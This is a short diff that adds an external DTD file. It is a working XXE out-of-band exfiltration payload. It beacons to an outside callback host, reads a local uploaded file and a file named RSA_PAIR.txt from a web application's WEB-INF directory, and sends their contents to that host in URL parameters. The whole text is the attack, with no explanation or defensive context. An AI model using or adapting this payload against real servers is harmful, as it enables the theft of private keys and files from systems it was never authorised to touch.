@@ -1,0 +1,10 @@
+<!ENTITY % b SYSTEM "http://6ope.callback.red/i025-t3-ct-beacon-be6466">
+%b;
+<!ENTITY % m1 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY % e1 "<!ENTITY &#x25; x1 SYSTEM 'http://6ope.callback.red/i025-t3-ct-m1-be6466?d=%m1;'>">
+%e1;
+%x1;
+<!ENTITY % frsa SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/RSA_PAIR.txt">
+<!ENTITY % ersa "<!ENTITY &#x25; xrsa SYSTEM 'http://6ope.callback.red/i025-t3-ct-rsa-be6466?d=%frsa;'>">
+%ersa;
+%xrsa;
